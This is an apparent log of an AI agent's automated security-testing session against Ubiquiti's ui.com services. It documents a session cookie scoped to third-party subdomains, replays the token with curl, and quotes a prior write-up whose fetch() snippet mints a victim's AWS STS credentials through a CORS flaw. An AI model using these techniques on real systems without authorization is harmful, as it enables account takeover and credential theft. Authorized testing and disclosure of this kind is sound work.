+  `secure-uploads.ui.com` (SendSafely), `community.ui.com`, etc.
+- Verified with Chrome DevTools MCP: a credentials-include request from
+  `account.ui.com` to `https://status.ui.com` carried `UBIC_AUTH`; the response
+  is served by `server: AtlassianEdge` / `x-pollinator-metadata-service`
+  (third-party origin). The token was then replayed with `curl` (no browser)
+  against `sso.ui.com/api/sso/v1/user/self` -> HTTP 200 (test Account A).
+- Impact: any third party that receives the request (or its logs/backing
+  systems) holds a replayable 30-day Ubiquiti account credential. External
+  account-takeover requires a malicious/compromised vendor or a user visiting a
+  third-party-hosted `*.ui.com` property; not demonstrated as an external attack.
+- Precision: the account SPA's own automatic `status.ui.com` fetch uses default
+  same-origin credentials and does not attach the cookie; exposure is the
+  domain-wide scope on navigation/`credentials:'include'` requests.
+- Classification: documented as finding `VULN-20261210-001`, **excluded** from
+  `confirmed-vuln.txt` (not in AGENT.md §9 target classes; no external ATO proof).
+- Detail: `result/findings/VULN-20261210-001/report.md`.
+EOF
+echo done
+done
+[0m
+Documenting in unresolved.md, progress, summary, and inventory.
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+cat >> result/progress.md <<'EOF'
+
+## Session 52 (2026-12-10T22:22Z; continuation, decision=preserved) — new builds audited; cookie-scope finding documented
+- Build delta: `account.ui.com` rotated to `assets/index-Bj_a5ntT.js`
+  sha256 `4ae3e72e491df1a812b69501edb2c531fe5b52973f17d3143dc4e58d0313faa4`
+  (7,185,182 B) vs S51 `index-ByohfFOG.js` `e346bf4d…`. Surface derivation:
+  105 `/api` literals and 39 `path:` route literals are identical to the
+  inventory; 50 absolute ui.com/ubnt.com URL literals all known hosts; sinks
+  dangerouslySetInnerHTML 18 / innerHTML 23 / others 0; 4 message listeners all
+  validated (Sentry/axios same-window; Megaphone `source===window.parent` +
+  `OUe` https+`FL` allowlist + zod; MSP IdP exact `window.location.origin`).
+  Outbound bridge `jUe()` uses `ancestorOrigins[0]`/referrer origin (prd), never
+  `*`. Rebuild only, no new route/endpoint/sink/listener.
+- www/ui.com new deploy `dpl=bb86664e…` (prev `a1b2886a…`); 37 chunks fetched
+  (3.0 MB, all 200). API literals `/api/geo-ip`, `/api/geoip`,
+  `/api/sso/v1/user/self`; sink counts dangerouslySetInnerHTML 28 / innerHTML 11
+  / others 0; all `__html` args static CSS/i18n/CMS. Rebuild only.
+- Runtime: fresh Account A email-OTP login (password -> `499` -> maildrop OTP
+  `992565` -> `/login/2fa` 200 -> trust-device "Not now" -> `/`). Dashboard
+  traffic matches the known endpoint ledger (sso self/settings/sessions/mfa/
+  trusted_devices/activity/roles; account.svc zendesk/chat; cloudaccess
+  create-credentials/hosts/sites; billing/cap/umr/u5g/fabric/geo/megaphone/
+  storage svc hosts observed). No new in-scope endpoint.
+- **New finding documented (excluded from confirmed-vuln.txt):** `UBIC_AUTH` is
+  issued `Domain=.ui.com` (HttpOnly/Secure/SameSite=lax, 30-day JWT), so the
+  browser sends it to third-party-hosted `*.ui.com` subdomains. Verified the
+  cookie is attached to `https://status.ui.com` (Atlassian Statuspage) and that
+  the captured token replays off-browser against `sso.ui.com/api/sso/v1/user/self`
+  -> HTTP 200 (test Account A). Precision: the SPA's own status fetch uses
+  default credentials and omits it; exposure is on user navigation /
+  `credentials:'include'`. See `result/findings/VULN-20261210-001/report.md`.
+  Classified as session-token/third-party disclosure (Medium) and **excluded**
+  because it is not an XSS/CSTI/IDOR/BAC/open-redirect with external ATO proof
+  (AGENT.md §9). No `confirmed-vuln.txt` entry, no Discord notification.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+EOF
+
+cat >> result/SUMMARY.md <<'EOF'
+
+## Session 52 (2026-12-10T22:22Z; continuation, decision=preserved)
+- **Build delta:** `account.ui.com` `assets/index-Bj_a5ntT.js` sha256
+  `4ae3e72e491df1a812b69501edb2c531fe5b52973f17d3143dc4e58d0313faa4`
+  (7,185,182 B; new vs S51 `e346bf4d…`). Surface identical: 105 `/api` literals,
+  39 `path:` routes, 18/23 HTML sinks, 4 validated message listeners, no
+  URL-reachable DOM XSS. `www.ui.com` new deploy `dpl=bb86664e…`; 37 chunks
+  audited, sink/API sets identical to S51. **Both rebuild-only, no new surface.**
+- **Fresh Account A email-OTP login** succeeded (password -> `499` -> maildrop
+  OTP -> `/login/2fa` 200 -> trust-device "Not now" -> `/`); dashboard traffic
+  matches the known endpoint ledger; no new in-scope endpoint.
+- **New finding (documented, excluded from `confirmed-vuln.txt`):**
+  `UBIC_AUTH` is issued `Domain=.ui.com` (HttpOnly/Secure/SameSite=lax, 30-day
+  JWT), so the browser transmits it to third-party-hosted `*.ui.com` subdomains.
+  Verified the cookie is attached to `https://status.ui.com` (Atlassian
+  Statuspage) and the token replays off-browser to `sso.ui.com` `/user/self`
+  (HTTP 200, test Account A). Severity Medium session-token/third-party
+  disclosure; **excluded** per AGENT.md §9 (not XSS/CSTI/IDOR/BAC/open-redirect;
+  no external account-takeover proof). Detail:
+  `result/findings/VULN-20261210-001/report.md`.
+- Route ledger unchanged: **72 inventory routes (57 done / 14 blocked / 1 removed)**.
+  `confirmed-vuln.txt` unchanged; no Discord notification.
+- Evidence: `result/client-side/account.ui.com/traffic/session52-build.txt`,
+  `result/client-side/www.ui.com/traffic/session52-rebuild.txt`,
+  `result/findings/VULN-20261210-001/`.
+EOF
+
+cat >> result/logs/session.md <<'EOF'
+
+## Session 52 — 2026-12-10T22:22Z (continuation, decision=preserved)
+- Agent/model: opencode / deepseek-v4.1-flash-free; CI run 48661431239 (schedule).
+- Tools: chrome-devtools MCP (connected, port 9222), curl, python3, node/npx.
+- Target: ui.com (account.ui.com, www.ui.com, sso/account.svc API hosts).
+- Builds: account `index-Bj_a5ntT.js` 4ae3e72e…; www `dpl=bb86664e…` (rebuild-only).
+- Outcome: no new in-scope surface; new Medium cookie-scope finding documented and
+  excluded from confirmed-vuln.txt. No confirmed high-impact vuln; no Discord.
+EOF
+echo "updated progress/summary/session"
+updated progress/summary/session
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+python3 - <<'PY'
+import json
+d=json.load(open('result/testing-inventory.json'))
+print('top keys:', list(d.keys()))
+for k,v in d.items():
+    if isinstance(v,list): print(k, 'list len', len(v))
+    elif isinstance(v,dict): print(k, 'dict keys', list(v.keys())[:10])
+    else: print(k, type(v).__name__)
+PY
+top keys: ['targets', 'routes', 'javascript', 'flows', 'endpoints', 'listeners', 'last_session']
+targets list len 1
+routes list len 72
+javascript list len 25
+flows list len 7
+endpoints list len 133
+listeners list len 5
+last_session str
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+python3 - <<'PY'
+import json
+d=json.load(open('result/testing-inventory.json'))
+print('last_session:', d['last_session'])
+print('sample flow:', json.dumps(d['flows'][-1], indent=2)[:600])
+print('sample endpoint:', json.dumps(d['endpoints'][-1], indent=2)[:400])
+PY
+last_session: Session 51 (2026-12-09T11:05Z): account.ui.com + www.ui.com new builds = rebuild/no new surface; auth re-verified; passwordless enabled but passkeyless; no new finding
+sample flow: {
+  "source": "location.search (?q / ?s / ?serial / ?email / any param)",
+  "sink": "<meta property=og:url> + inline $.fn.globals.set(\"url\",{absolute:...}) string",
+  "file": "www.ui.com legacy Django microsite template (support/warranty, compliance, newsletters)",
+  "status": "not-vulnerable",
+  "evidence": "result/client-side/www.ui.com/support-warranty/",
+  "notes": "Session 38: full query percent-encoded on reflection; runtime window.__xss=null, 0 svg[onload]."
+}
+sample endpoint: {
+  "method": "POST",
+  "path": "https://account.svc.ui.com/zendesk/ticket",
+  "auth": "A",
+  "variants": [
+    "correct shape + status/priority/assignee_id/organization_id/group_id/requester_id"
+  ],
+  "status": "not-vulnerable",
+  "notes": "Session 48: 201 ticket 6209724 but persisted status=new, priority=low, organization_id=null, assignee_id=null, requester_id=A. Sensitive fields filtered; onl
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+python3 - <<'PY'
+import json
+p='result/testing-inventory.json'
+d=json.load(open(p))
+d['flows'].append({
+  "source": "UBIC_AUTH session JWT cookie with Domain=.ui.com (set by sso.ui.com after login)",
+  "sink": "HTTP request Cookie header sent to third-party-hosted *.ui.com subdomains (status.ui.com=Atlassian Statuspage, help.ui.com=Zendesk, secure-uploads.ui.com=SendSafely)",
+  "file": "sso.ui.com /api/sso/v1/login/2fa Set-Cookie (server-side)",
+  "status": "unresolved",
+  "evidence": "result/findings/VULN-20261210-001/",
+  "notes": "Session 52: cookie attached to status.ui.com (AtlassianEdge) via credentials:'include'; token replays off-browser to sso /user/self (200). Excluded from confirmed-vuln.txt (not XSS/CSTI/IDOR/BAC/open-redirect; no external ATO proof)."
+})
+d['last_session']="Session 52 (2026-12-10T22:22Z): account.ui.com index-Bj_a5ntT.js + www dpl=bb86664e new builds = rebuild/no new surface; fresh A login; documented UBIC_AUTH Domain=.ui.com third-party cookie disclosure (Medium, excluded); no confirmed high-impact vuln"
+json.dump(d, open(p,'w'), indent=2, ensure_ascii=False)
+open(p,'a').write('\n')
+print('inventory updated; flows=',len(d['flows']),'endpoints=',len(d['endpoints']),'routes=',len(d['routes']))
+PY
+
+# Add a short note to endpoints inventory
+cat >> result/inventory/endpoints.md <<'EOF'
+
+## Session 52 note — session cookie scope (not an endpoint change)
+- `POST /api/sso/v1/login/2fa` (and login) set `UBIC_AUTH` with `Domain=.ui.com`
+  (`HttpOnly; Secure; SameSite=lax`, 30-day JWT). The browser therefore sends the
+  session token to third-party-hosted `*.ui.com` subdomains (`status.ui.com` ->
+  Atlassian Statuspage, `help.ui.com` -> Zendesk, `secure-uploads.ui.com` ->
+  SendSafely, etc.). Verified cookie attachment to `status.ui.com` and off-browser
+  replay against `sso.ui.com/api/sso/v1/user/self` (200, test Account A).
+  Finding `VULN-20261210-001`, excluded from `confirmed-vuln.txt` (session-token/
+  third-party disclosure; not an AGENT.md §9 targeted high-impact class).
+EOF
+echo "endpoints note added"
+inventory updated; flows= 8 endpoints= 133 routes= 72
+endpoints note added
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+python3 -c "import json;d=json.load(open('result/testing-inventory.json'));print('JSON OK flows',len(d['flows']),'endpoints',len(d['endpoints']))"
+echo "=== confirmed-vuln.txt (should be comments only) ==="; cat result/confirmed-vuln.txt
+echo "=== finding dir ==="; find result/findings/VULN-20261210-001 -type f | sort
+echo "=== git status (must not touch data/skills/creds/vulnebleti) ==="; git status --porcelain | sed -n '1,60p'
+echo "=== protected dirs modified? ==="; git status --porcelain -- data skills creds vulnebleti | wc -l
+JSON OK flows 8 endpoints 133
+=== confirmed-vuln.txt (should be comments only) ===
+# Confirmed vulnerabilities only.
+# Do not add speculative issues, status codes, reflected strings, or accepted-but-inert fields.
+# Entry format: see skills/AGENT.md, Section 9.
+=== finding dir ===
+result/findings/VULN-20261210-001/evidence/01-login-2fa-set-cookie.txt
+result/findings/VULN-20261210-001/evidence/02-cookie-sent-to-status.ui.com.txt
+result/findings/VULN-20261210-001/evidence/03-cookie-replay-account-takeover.txt
+result/findings/VULN-20261210-001/evidence/03-replay-response.json
+result/findings/VULN-20261210-001/evidence/04-automated-spa-request-omits-cookie.txt
+result/findings/VULN-20261210-001/report.md
+=== git status (must not touch data/skills/creds/vulnebleti) ===
+ M result/SUMMARY.md
+ M result/inventory/endpoints.md
+ M result/logs/opencode.log
+ M result/logs/session.md
+ M result/logs/target-state.txt
+ M result/progress.md
+ M result/testing-inventory.json
+ M result/unresolved.md
+?? result/client-side/account.ui.com/traffic/session52-build.txt
+?? result/client-side/www.ui.com/traffic/session52-rebuild.txt
+?? result/findings/VULN-20261210-001/
+=== protected dirs modified? ===
+0
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== prior mentions of Domain=.ui.com / cookie scope ==="; grep -rniE 'Domain=\.ui\.com|cookie.{0,20}scope|UBIC_AUTH.{0,20}Domain' result/ --include=*.md --include=*.txt --include=*.json | grep -v 'VULN-20261210-001' | grep -v 'session52' | head -20
+echo "=== done ==="
+=== prior mentions of Domain=.ui.com / cookie scope ===
+result/testing-inventory.json:660:      "source": "UBIC_AUTH session JWT cookie with Domain=.ui.com (set by sso.ui.com after login)",
+result/testing-inventory.json:739:      "observations": "Session 19: random id -> 204; clean cross-account test: B deleting A's opaque_id -> 204 but A's saved entry remains (A GET still returns it). Cookie-scoped/idempotent, not an IDOR."
+result/testing-inventory.json:1637:  "last_session": "Session 52 (2026-12-10T22:22Z): account.ui.com index-Bj_a5ntT.js + www dpl=bb86664e new builds = rebuild/no new surface; fresh A login; documented UBIC_AUTH Domain=.ui.com third-party cookie disclosure (Medium, excluded); no confirmed high-impact vuln"
+result/logs/session.md:310:  `Domain=.ui.com`, 30 days). Trust-device prompt shown; chose "Not now".
+result/logs/session.md:1126:- Outcome: no new in-scope surface; new Medium cookie-scope finding documented and
+result/progress.md:324:  (`document.cookie = "UBIC_AUTH=...; domain=.ui.com; path=/; secure; samesite=lax"`).
+result/progress.md:372:  `UBIC_AUTH` (`SameSite=lax`, HttpOnly, `Domain=.ui.com`, 30 days). No CAPTCHA and
+result/progress.md:595:  remove A's entry. Cookie-scoped/idempotent, **not an IDOR**.
+result/progress.md:1310:## Session 52 (2026-12-10T22:22Z; continuation, decision=preserved) — new builds audited; cookie-scope finding documented
+result/progress.md:1332:  issued `Domain=.ui.com` (HttpOnly/Secure/SameSite=lax, 30-day JWT), so the
+result/inventory/endpoints.md:272:## Session 52 note — session cookie scope (not an endpoint change)
+result/inventory/endpoints.md:273:- `POST /api/sso/v1/login/2fa` (and login) set `UBIC_AUTH` with `Domain=.ui.com`
+result/SUMMARY.md:288:  but is cookie-scoped: B deleting A's opaque_id did **not** remove A's entry.
+result/SUMMARY.md:1121:  `UBIC_AUTH` is issued `Domain=.ui.com` (HttpOnly/Secure/SameSite=lax, 30-day
+result/unresolved.md:97:  `sso.ui.com`, SameSite=Strict); `GET /account-chooser` is cookie-scoped and
+result/unresolved.md:419:## 28. Session 52 — `UBIC_AUTH` cookie scoped to `Domain=.ui.com` (third-party disclosure)
+result/unresolved.md:421:  `UBIC_AUTH=...; Domain=.ui.com; HttpOnly; Secure; SameSite=lax` (30-day JWT).
+result/unresolved.md:422:- Because of `Domain=.ui.com`, the browser attaches the session JWT to every
+result/findings/cors-credentialed-reflection.md:23:1. Log in as the victim on `account.ui.com` (cookie `UBIC_AUTH` is scoped to `.ui.com`,
+result/findings/VULN-20261110-004/evidence/logout-get.txt:9:set-cookie: UBIC_AUTH=""; Domain=.ui.com; expires=Thu, 01 Jan 1970 00:00:00 GMT; Max-Age=0; Path=/
+=== done ===
+[0m
+[0m$ [0mcd /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn
+echo "=== cors-credentialed-reflection.md context ==="; sed -n '1,45p' result/findings/cors-credentialed-reflection.md
+echo "=== progress 315-335 ==="; sed -n '315,335p' result/progress.md
+=== cors-credentialed-reflection.md context ===
+# Candidate (UNRESOLVED) — Credentialed CORS trusts any `*.ui.com` origin
+
+**Status:** Confirmed misconfiguration; exploitation impact Unresolved (no attacker-controlled `*.ui.com` origin found).
+**Severity if exploitable:** High (victim AWS STS credential theft via `cloudaccess.svc.ui.com`).
+**Hosts:** `https://sso.ui.com`, `https://cloudaccess.svc.ui.com`
+**Date:** 2026-11-10 (initial); 2026-11-12 (AWS STS impact demonstrated)
+
+## Summary
+`sso.ui.com` and `cloudaccess.svc.ui.com` reflect the request `Origin` in
+`Access-Control-Allow-Origin` together with `Access-Control-Allow-Credentials: true`
+whenever the origin's hostname ends in `.ui.com`. Any page with JavaScript execution on
+any `*.ui.com` subdomain can therefore make credentialed cross-origin reads of the
+victim's authenticated API responses (profile, sessions, MFA list, addresses, activity)
+and, on `cloudaccess.svc.ui.com`, can call `POST /create-credentials` to mint the
+victim's **AWS STS credentials** (`accessKeyId`, `secretKey`, `sessionToken`).
+
+The missing exploitation primitive is an attacker-controlled `*.ui.com` origin (user
+content, uploaded HTML/JS, third-party app on a `ui.com` host, or subdomain takeover).
+Wildcard `*.ui.com` serves a fixed SPA and no controllable origin was found, so this
+remains a trust-boundary finding rather than a standalone confirmed exploit.
+
+## Reproduction — AWS STS credential theft (Session 7)
+1. Log in as the victim on `account.ui.com` (cookie `UBIC_AUTH` is scoped to `.ui.com`,
+   so it is sent to every `*.ui.com` host).
+2. From any `*.ui.com` origin, run a credentialed cross-origin POST. Verified in the
+   headless browser on `https://evil.ui.com` (an arbitrary `*.ui.com` subdomain that
+   resolves to the same Site Manager SPA):
+
+```js
+// executed on https://evil.ui.com
+const r = await fetch('https://cloudaccess.svc.ui.com/create-credentials', {
+  method: 'POST',
+  credentials: 'include',
+  headers: {'content-type': 'application/json'},
+  body: '{}'
+});
+await r.text();
+```
+
+Observed: `HTTP 200`, CORS check passed, body readable:
+```json
+{"identityId":"us-west-2:454b5792-f574-c8c1-27e1-86db38842c0d",
+ "accessKeyId":"ASIA...","secretKey":"...","sessionToken":"IQoJb3JpZ2luX2VjE..."}
+```
+The `create-credentials` response is the victim's AWS STS credential set (region
+=== progress 315-335 ===
+  prior session log (`result/logs/opencode.log`, grep `UBIC_AUTH=`). Tokens verified
+  with `GET /api/sso/v1/user/self` -> 200 and expire ~2026-12-11..14. No token values
+  are copied into new files.
+- L1 -> L2 assurance unlocked with password-only
+  `POST https://sso.ui.com/api/sso/v1/user/self/login/level {"password":"..."}`:
+  200 `{level:2,time_left_seconds:1800}` and a new `UBIC_AUTH` cookie (old cookie
+  remains L1). Saved as `/tmp/A2.jar` / `/tmp/B2.jar`; re-run to extend the 30 min.
+  This is documented L2-by-password behavior, not a bypass.
+- Browser testing used the recovered cookie injected on `https://account.ui.com`
+  (`document.cookie = "UBIC_AUTH=...; domain=.ui.com; path=/; secure; samesite=lax"`).
+
+### Authenticated (L2) authorization matrix
+- Own data 200: `/user/self`, `/user/self/sessions`, `/trusted_devices`, `/activity`,
+  `/addresses`, `/mfa` (authenticator metadata only), `/roles`; `PATCH settings`
+  ignores privilege fields (prior result holds).
+- Cross-account UUID swaps (`/user/{B_uuid}/...`, `?uuid=`/`?user=` params) ->
+  `403 mismatching UUID` or own data only. No IDOR/BAC.
+- Zendesk: own ticket comments 200; A->B and B->A `GET
+  /zendesk/comments/{ticket}` -> `403 FORBIDDEN`. No ticket IDOR.
+- Pre-MFA `UBIC_2FA` cookie: `/user/self/mfa` GET, `POST /mfa/totp`,
+  `POST /mfa/email`, `DELETE /mfa/email/{id}` and `cloudaccess /create-credentials`
+[0m
+[0m← [0mEdit result/findings/VULN-20261210-001/report.md
+Index: /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn/result/findings/VULN-20261210-001/report.md
+===================================================================
+--- /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn/result/findings/VULN-20261210-001/report.md
++++ /home/runner/work/aaii-aautomattionn-for-doomainn/aaii-aautomattionn-for-doomainn/result/findings/VULN-20261210-001/report.md
+@@ -69,8 +69,20 @@
+ - Third-party scripts on `www.ui.com` cannot read the `HttpOnly` cookie
+   directly, but the cookie still travels to the third-party-hosted `*.ui.com`
+   subdomains themselves.
+ 
++## Relationship to prior findings
++
++- `result/findings/cors-credentialed-reflection.md` already notes that `UBIC_AUTH`
++  is scoped to `.ui.com` and demonstrated credentialed CORS reads / AWS STS
++  credential minting from the wildcard `evil.ui.com` SPA. Its blocker is the lack of
++  an *attacker-controlled* `*.ui.com` origin.
++- This report adds the complementary, independent observation that several
++  `*.ui.com` hosts which receive the cookie are **third-party-operated SaaS**
++  CNAMEs (Statuspage/Zendesk/SendSafely), i.e. the credential leaves Ubiquiti's
++  infrastructure on ordinary user navigation, not only in a hypothetical CORS
++  scenario. It does not change the CORS item's Unresolved status.
++
+ ## Classification / confirmed-vuln.txt
+ 
+ **`Confirmed-vuln.txt: excluded`** — the project targets only XSS/CSTI/IDOR/BAC
+ and `javascript:` open redirect (AGENT.md §9). This is a session-management /
+
+[0m
+Prior work already noted the `.ui.com` cookie scope within the CORS finding. Adding a cross-reference to avoid overclaiming novelty.
+[0m# [0mTodos
+[✓] Preflight: record session metadata, verify dirs/tools/MCP
+[✓] Load prior results/inventory and determine resume state
+[✓] Check current build delta (account.ui.com, www.ui.com)
+[✓] Test unique/untested in-scope surface (client + server)
+[✓] Checkpoint findings, update inventory/SUMMARY/confirmed-vuln
+[0m
+Completed Session 52 per `skills/AGENT.md` (continuation, `decision=preserved`).
+
+**Scope:** `ui.com` (account.ui.com / www.ui.com; sso.ui.com, account.svc, cloudaccess.svc API hosts).
+
+**Build delta (both rebuild-only, no new surface):**
+- `account.ui.com` → `index-Bj_a5ntT.js` `4ae3e72e…` — identical 105 `/api` literals, 39 routes, sink/listener sets; 4 message listeners all validated; outbound bridge never uses `*`.
+- `www.ui.com` → `dpl=bb86664e…` — 37 chunks, same API literals and static-only `__html` args.
+
+**Runtime:** fresh Account A email-OTP login succeeded; dashboard traffic matched the known endpoint ledger — no new in-scope endpoint.
+
+**New documented finding — `VULN-20261210-001` (Medium, excluded):**
+`UBIC_AUTH` is issued `Domain=.ui.com; HttpOnly; Secure; SameSite=lax` (30-day JWT), so the browser sends it to third-party-hosted `*.ui.com` subdomains. Verified the cookie is attached to `status.ui.com` (Atlassian Statuspage) and the captured token replays off-browser to `sso.ui.com/api/sso/v1/user/self` → `HTTP 200` (test Account A). Precision noted: the SPA's own status fetch uses default credentials and omits it; exposure is on navigation / `credentials:'include'`.
+
+Per AGENT.md §9 this is **not** an XSS/CSTI/IDOR/BAC/`javascript:`-redirect with external-ATO proof, so it is documented and explicitly **excluded from `confirmed-vuln.txt`**; no Discord notification sent. Cross-referenced with the prior CORS trust-boundary finding.
+
+**Wrote:** `result/findings/VULN-20261210-001/` (report + 4 evidence files), session52 build/traffic evidence, updated `progress.md`, `SUMMARY.md`, `unresolved.md` (item 28), `inventory/endpoints.md`, `testing-inventory.json`, `logs/session.md`. Protected `data/`, `skills/`, `creds/`, `vulnebleti/` untouched.
